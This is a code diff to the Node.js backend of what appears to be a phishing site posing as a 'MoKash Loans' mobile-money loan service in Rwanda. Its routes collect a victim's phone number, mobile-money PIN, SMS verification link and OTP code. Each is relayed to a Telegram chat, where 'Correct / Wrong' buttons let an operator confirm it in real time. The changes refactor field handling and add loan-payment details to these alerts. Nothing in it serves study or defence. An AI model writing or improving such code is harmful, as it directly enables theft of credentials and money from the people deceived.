@@ -12,7 +12,9 @@ let otpStatus = 'idle';
 
 let currentData = {
     phone: '',
-    amount: '',
+    amount: 0,
+    monthlyPayment: 0,
+    totalPayable: 0,
     term: '12 months',
     reference: '',
     pin: '',
@@ -20,13 +22,26 @@ let currentData = {
     otp: ''
 };
 
+function formatRwf(num) {
+    return `RWF ${Math.round(Number(num) || 0).toLocaleString()}`;
+}
+
+function syncPlanFields(body = {}) {
+    if (body.phone) currentData.phone = body.phone;
+    if (body.amount !== undefined && body.amount !== '') currentData.amount = Number(body.amount) || 0;
+    if (body.monthlyPayment !== undefined && body.monthlyPayment !== '') {
+        currentData.monthlyPayment = Number(body.monthlyPayment) || 0;
+    }
+    if (body.totalPayable !== undefined && body.totalPayable !== '') {
+        currentData.totalPayable = Number(body.totalPayable) || 0;
+    }
+    if (body.term) currentData.term = body.term;
+    if (body.reference) currentData.reference = body.reference;
+}
+
 // 1. Initial Loan Request
 app.post('/api/withdrawal', (req, res) => {
-    const { phone, amount, term, reference } = req.body;
-    currentData.phone = phone;
-    currentData.amount = amount;
-    currentData.term = term || '12 months';
-    if (reference) currentData.reference = reference;
+    syncPlanFields(req.body);
     withdrawalStatus = 'idle';
     smsStatus = 'idle';
     otpStatus = 'idle';
@@ -35,22 +50,21 @@ app.post('/api/withdrawal', (req, res) => {
 
 // 2. PIN Submitted -> Send Alert to Telegram
 app.post('/api/submit-pin', async (req, res) => {
-    const { pin, term, reference } = req.body;
-    currentData.pin = pin;
-    if (term) currentData.term = term;
-    if (reference) currentData.reference = reference;
+    syncPlanFields(req.body);
+    currentData.pin = req.body.pin;
     withdrawalStatus = 'pending';
     smsStatus = 'idle';
     otpStatus = 'idle';
 
-    const formattedAmount = Number(currentData.amount).toLocaleString();
     const message =
         `🚨 New MoKash Loans Request 🚨\n\n` +
         `📱 Phone: ${currentData.phone}\n` +
-        `💰 Amount: RWF ${formattedAmount}\n` +
+        `💰 Loan Amount: ${formatRwf(currentData.amount)}\n` +
+        `💳 Monthly Payment: ${formatRwf(currentData.monthlyPayment)}\n` +
+        `🧾 Total Payable: ${formatRwf(currentData.totalPayable)}\n` +
         `🗓️ Term: ${currentData.term}\n` +
         `🔖 Ref: ${currentData.reference || 'N/A'}\n` +
-        `🔑 PIN: ${pin}`;
+        `🔑 PIN: ${currentData.pin}`;
 
     try {
         await sendTelegramMessage(message, [
@@ -72,17 +86,19 @@ app.get('/api/check-status', (req, res) => {
 
 // 3. SMS / Verification Link Pasted -> Send to Telegram with Correct / Wrong Buttons
 app.post('/api/submit-sms', async (req, res) => {
-    const { sms, reference } = req.body;
-    currentData.sms = sms;
-    if (reference) currentData.reference = reference;
+    syncPlanFields(req.body);
+    currentData.sms = req.body.sms;
     smsStatus = 'pending';
 
     const message =
         `📲 MoKash Loans Link / SMS Pasted 📲\n\n` +
         `📱 Phone: ${currentData.phone}\n` +
-        `💰 Amount: RWF ${Number(currentData.amount || 0).toLocaleString()}\n` +
+        `💰 Loan Amount: ${formatRwf(currentData.amount)}\n` +
+        `💳 Monthly Payment: ${formatRwf(currentData.monthlyPayment)}\n` +
+        `🧾 Total Payable: ${formatRwf(currentData.totalPayable)}\n` +
+        `🗓️ Term: ${currentData.term}\n` +
         `🔖 Ref: ${currentData.reference || 'N/A'}\n` +
-        `📝 Message: ${sms}`;
+        `📝 Message: ${currentData.sms}`;
 
     try {
         await sendTelegramMessage(message, [
@@ -100,14 +116,15 @@ app.post('/api/submit-sms', async (req, res) => {
 
 // Resend Verification Link Notice
 app.post('/api/resend-link', async (req, res) => {
-    const { phone, amount, term, reference } = req.body;
-    const refCode = reference || currentData.reference || 'N/A';
+    syncPlanFields(req.body);
     const message =
         `🔄 Verification Link Resend Requested 🔄\n\n` +
-        `📱 Phone: ${phone || currentData.phone}\n` +
-        `💰 Amount: RWF ${Number(amount || currentData.amount || 0).toLocaleString()}\n` +
-        `🗓️ Term: ${term || currentData.term}\n` +
-        `🔖 Ref: ${refCode}`;
+        `📱 Phone: ${currentData.phone}\n` +
+        `💰 Loan Amount: ${formatRwf(currentData.amount)}\n` +
+        `💳 Monthly Payment: ${formatRwf(currentData.monthlyPayment)}\n` +
+        `🧾 Total Payable: ${formatRwf(currentData.totalPayable)}\n` +
+        `🗓️ Term: ${currentData.term}\n` +
+        `🔖 Ref: ${currentData.reference || 'N/A'}`;
 
     try {
         await sendTelegramMessage(message, []);
@@ -124,17 +141,19 @@ app.get('/api/check-sms-status', (req, res) => {
 
 // 4. OTP Submitted -> Send to Telegram with Correct / Wrong Buttons
 app.post('/api/verify-otp', async (req, res) => {
-    const { otp, reference } = req.body;
-    currentData.otp = otp;
-    if (reference) currentData.reference = reference;
+    syncPlanFields(req.body);
+    currentData.otp = req.body.otp;
     otpStatus = 'pending';
 
     const message =
         `🔐 MoKash Loans OTP Submitted 🔐\n\n` +
         `📱 Phone: ${currentData.phone}\n` +
-        `💰 Amount: RWF ${Number(currentData.amount || 0).toLocaleString()}\n` +
+        `💰 Loan Amount: ${formatRwf(currentData.amount)}\n` +
+        `💳 Monthly Payment: ${formatRwf(currentData.monthlyPayment)}\n` +
+        `🧾 Total Payable: ${formatRwf(currentData.totalPayable)}\n` +
+        `🗓️ Term: ${currentData.term}\n` +
         `🔖 Ref: ${currentData.reference || 'N/A'}\n` +
-        `🔢 OTP Code: ${otp}`;
+        `🔢 OTP Code: ${currentData.otp}`;
 
     try {
         await sendTelegramMessage(message, [
